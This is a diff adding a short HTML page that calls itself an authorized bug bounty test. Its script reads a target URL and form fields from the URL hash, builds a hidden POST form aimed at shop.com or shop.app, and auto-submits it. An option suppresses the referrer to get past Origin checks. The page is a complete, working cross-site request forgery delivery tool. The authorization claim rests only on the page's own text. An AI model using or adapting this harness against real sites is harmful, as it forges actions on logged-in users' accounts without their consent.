@@ -1,0 +1,14 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset=utf-8><title>cross-site form delivery test</title>
+<p>Security test page (authorized bug bounty, own test account). Submits one form with a marker to the address in the hash.</p>
+<script>
+// hash: JSON {a:action, e:enctype, f:{name:value}, n:1 for Origin null}
+const c=JSON.parse(decodeURIComponent(location.hash.slice(1)||'{}'));
+if(c.a && /^https:\/\/shop\.(com|app)\//.test(c.a)){
+ if(c.n){const m=document.createElement('meta');m.name='referrer';m.content='no-referrer';document.head.append(m);}
+ const f=document.createElement('form');f.method='post';f.action=c.a;f.enctype=c.e||'application/x-www-form-urlencoded';
+ for(const k in c.f||{}){const i=document.createElement('input');i.type='hidden';i.name=k;i.value=c.f[k];f.append(i);}
+ const b=document.createElement('button');b.textContent='send';f.append(b);document.body.append(f);
+ if(!c.w)setTimeout(()=>f.submit(),300);
+}
+</script>
